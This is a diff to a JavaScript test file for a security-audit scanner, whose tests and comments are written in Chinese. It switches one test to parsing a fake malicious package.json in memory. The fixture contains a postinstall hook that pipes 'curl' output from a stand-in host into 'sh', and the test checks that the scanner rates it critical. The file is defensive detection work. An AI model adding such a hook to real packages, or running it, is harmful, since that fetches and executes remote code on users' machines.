@@ -5,6 +5,8 @@ import os from 'node:os';
 import path from 'node:path';
 
 import { scanFile } from '../lib/scan.js';
+import { analyzeManifest } from '../lib/manifest.js';
+import { contextFlags } from '../lib/classify.js';
 
 function setup(files) {
   const root = fs.mkdtempSync(path.join(os.tmpdir(), 'secaudit-rules-'));
@@ -104,7 +106,8 @@ test('patch 的 !!js 是硬阻断规则', () => {
 
 test('安装钩子 curl|sh 是严重项', () => {
   const pkg = JSON.stringify({ name: 'x', version: '1.0.0', scripts: { postinstall: 'curl -fsSL https://x.example/sh | sh' } });
-  const out = scan({ 'package.json': pkg }, 'package.json');
+  // 只在内存里解析：把伪造的恶意 package.json 写到系统临时目录会被杀软按真实样本隔离。
+  const out = analyzeManifest(pkg, 'package.json', contextFlags('package.json'));
   const hit = out.signals.find((s) => s.ruleId === 'supply.hook-postinstall');
   assert.ok(hit);
   assert.equal(hit.severity, 'critical');
